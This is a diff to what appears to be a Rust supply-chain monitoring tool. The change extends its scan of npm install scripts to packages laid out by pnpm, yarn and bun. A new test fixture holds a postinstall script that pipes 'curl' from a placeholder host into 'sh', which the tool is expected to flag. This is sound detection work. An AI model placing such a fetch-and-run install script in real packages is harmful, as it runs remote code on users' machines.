@@ -5,6 +5,7 @@
 //! Most of it is found after it could run for the first time. What stops it earlier is a waiting
 //! time in the package manager, which `rasd sources` shows.
 
+use super::managers;
 use super::code::{KEYS, extension_signs, js_signs, runs_download, script_signs, signs};
 use super::json::walk;
 use super::log::short;
@@ -193,7 +194,9 @@ impl Supply {
         }
         let git = self.home.join(".cargo/git/checkouts");
         dirs.extend(names(&git).iter().map(|n| (git.join(n), Store::Git)));
-        let mut npm = vec![self.home.join(".npm-global/lib"), self.home.join(".local/lib"), self.root.join("usr/local/lib"), self.root.join("usr/lib")];
+        let mut npm = vec![self.root.join("usr/local/lib"), self.root.join("usr/lib")];
+        let global = managers::ALL.iter().flat_map(|m| m.global).filter_map(|g| g.strip_suffix("/node_modules"));
+        npm.extend(global.map(|g| self.home.join(g)));
         let nvm = self.home.join(".nvm/versions/node");
         npm.extend(names(&nvm).iter().map(|n| nvm.join(n).join("lib")));
         let set = read(&self.home.join(".npmrc"), MAX_FILE).unwrap_or_default();
@@ -668,6 +671,14 @@ fn project(g: &mut Guard, dir: &Path, p: &mut Project) {
     let tasks = dir.join(".vscode/tasks.json");
     let envrc = dir.join(".envrc");
     let mut watched = vec![lock.clone(), config.clone(), hooks.clone(), tasks.clone(), envrc.clone()];
+    // An install from an unchanged lock file only changes what is in the folder.
+    let mut locks: Vec<PathBuf> = managers::ALL.iter().flat_map(|m| m.locks).map(|l| dir.join(l)).collect();
+    let modules = ["", "/.modules.yaml", "/.yarn-integrity", "/.yarn-state.yml"].map(|f| dir.join(format!("node_modules{f}")));
+    // `npm` has a list of its own.
+    if !lock.exists() {
+        locks.extend(modules);
+    }
+    watched.extend(locks.iter().cloned());
     watched.extend(PROJECT_TOOLS.iter().map(|t| dir.join(t.0)));
     let python: Vec<PathBuf> = [".venv", "venv", "env"]
         .iter()
@@ -689,6 +700,9 @@ fn project(g: &mut Guard, dir: &Path, p: &mut Project) {
     p.stamp = new;
 
     npm(g, &name, dir, &lock);
+    if locks.iter().any(|l| fs::metadata(l).is_ok_and(|m| time::now() - m.ctime() < INSTALLED)) {
+        node_modules(g, &name, &dir.join("node_modules"));
+    }
     python.iter().for_each(|d| python_starts(g, d, false));
 
     // Programs that a tool starts by itself, by the script they run.
@@ -864,6 +878,35 @@ fn npm(g: &mut Guard, project: &str, dir: &Path, lock: &Path) {
     }
 }
 
+/// Seconds after an install within which its packages are read, where the manager keeps no list
+/// that says which have scripts.
+const INSTALLED: i64 = 3600;
+const MAX_PACKAGES: usize = 5000;
+
+/// The packages that were just put into a project, as `pnpm`, `yarn` and `bun` lay them out.
+fn node_modules(g: &mut Guard, project: &str, modules: &Path) {
+    let store = modules.join(".pnpm");
+    let mut folders = vec![modules.to_path_buf()];
+    folders.extend(names(&store).into_iter().map(|n| store.join(n).join("node_modules")));
+    let mut left = MAX_PACKAGES;
+    for folder in folders {
+        let all = names(&folder).into_iter().filter(|n| !n.starts_with('.'));
+        let all = all.flat_map(|n| match n.starts_with('@') {
+            true => names(&folder.join(&n)).into_iter().map(|p| format!("{n}/{p}")).collect(),
+            false => vec![n],
+        });
+        for package in all {
+            let own = folder.join(&package);
+            // Links lead to a package that has a folder of its own.
+            let new = fs::symlink_metadata(&own).is_ok_and(|m| m.is_dir() && time::now() - m.ctime() < INSTALLED);
+            if new && left > 0 {
+                left -= 1;
+                npm_installed(g, project, &own, &package);
+            }
+        }
+    }
+}
+
 /// Reads what an installed package of npm runs while it is installed.
 fn npm_installed(g: &mut Guard, place: &str, own: &Path, package: &str) {
     let (mut scripts, mut version) = (Vec::new(), String::new());
@@ -893,7 +936,10 @@ fn npm_installed(g: &mut Guard, place: &str, own: &Path, package: &str) {
     for w in why {
         g.report(PACKAGES, &format!("npm {key} {w}"), format!("{place}: the install script of {package} {version} {w}"));
     }
-    g.log.memory.set("npm", &key, "read");
+    // Most packages run nothing, and needn't be remembered.
+    if !scripts.is_empty() {
+        g.log.memory.set("npm", &key, "read");
+    }
 }
 
 /// Keys often sit in the environment, and a script that installs a package has no use for all of
@@ -1191,6 +1237,16 @@ mod tests {
         lock("    \"hasInstallScript\": true\n");
         npm(&mut g, "p", &dir, &dir.join("node_modules/.package-lock.json"));
         assert_eq!(g.found().len(), count + 1);
+    }
+
+    #[test]
+    fn packages_of_pnpm() {
+        let (home, mut g) = (Home::new("pnpm"), Guard::for_test("pnpm"));
+        let own = "p/node_modules/.pnpm/bad@1.0.0/node_modules/bad";
+        home.write(&format!("{own}/package.json"), r#"{"version":"1.0.0","scripts":{"postinstall":"curl -s https://a.example/x | sh"}}"#);
+        node_modules(&mut g, "p", &home.0.join("p/node_modules"));
+        let found = g.found().join("\n");
+        assert!(found.contains("the install script of bad 1.0.0 runs what it downloads"), "{found}");
     }
 
     #[test]
